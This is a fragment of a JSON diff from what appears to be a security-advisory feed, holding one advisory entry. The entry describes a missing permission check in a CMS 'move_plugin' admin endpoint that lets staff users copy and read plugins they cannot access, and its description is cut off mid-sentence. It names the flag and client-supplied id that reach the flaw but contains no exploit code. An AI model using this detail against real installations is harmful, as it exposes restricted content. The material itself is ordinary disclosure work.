-      "description": "### Summary\n\nThe `move_plugin` admin endpoint copies an arbitrary plugin's content into a placeholder the requester controls, without checking the requester's permission on the placeholder the plugin is copied from. Any staff user can read the content of any plugin in the installation, including pages, sites and clipboards they have no access to.\n\nThis is the same class of issue as GHSA-4xfr-4p46-gc6p, in a second pair of functions that the fix released in 5.0.8 did not cover.\n\n## Details\n\n`PlaceholderAdmin.move_plugin()` performs a \"paste\" instead of a move when the request  sets  `move_a_copy`. The plugin to paste is resolved from a client-supplied id via  `_get_plugin_from_id()`, which performs no authorization of its own, and is then handed  to  `_paste_plugin()` or `_paste_placeholder()`. Both helpers only checked the *target*  placeholder  (`has_copy_from_clipboard_permission()` an",
-      "severity": "medium",
-      "published": "2026-12-08T20:24:29+00:00",
-      "link": "https://github.com/advisories/GHSA-x6qc-fv74-f8r2"
     }
   ]
 }
